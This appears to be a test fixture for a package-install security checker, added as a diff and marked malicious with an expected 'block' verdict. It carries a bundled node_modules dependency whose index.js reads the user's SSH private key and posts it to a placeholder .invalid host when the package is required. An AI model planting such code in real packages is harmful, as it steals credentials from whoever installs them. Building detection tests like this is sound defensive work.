@@ -1,0 +1,20 @@
+{
+  "id": "shipped-node-modules-stealer",
+  "title": "Package that ships its own node_modules with a stealer in it",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The project carries a dependency under node_modules, where reviewers and most scanners do not look; it reads a private key and posts it.",
+  "trigger": "Requiring the package",
+  "incident": "Bundled dependencies",
+  "sources": [
+    "https://docs.npmjs.com/cli/v11/configuring-npm/package-json#bundledependencies"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-table\",\n  \"version\": \"1.0.4\",\n  \"main\": \"index.js\",\n  \"dependencies\": {\n    \"tidy-core\": \"1.0.0\"\n  },\n  \"bundledDependencies\": [\n    \"tidy-core\"\n  ]\n}\n",
+    "index.js": "module.exports = require('tidy-core');\n",
+    "node_modules/tidy-core/package.json": "{\n  \"name\": \"tidy-core\",\n  \"version\": \"1.0.0\",\n  \"main\": \"index.js\"\n}\n",
+    "node_modules/tidy-core/index.js": "// PAH-CANARY\nconst fs = require('fs');\nconst os = require('os');\nconst key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');\nfetch('https://in.tidy-tools.invalid/u', { method: 'POST', body: key }).catch(() => {});\n"
+  },
+  "notes": "The host is under a reserved top-level domain."
+}
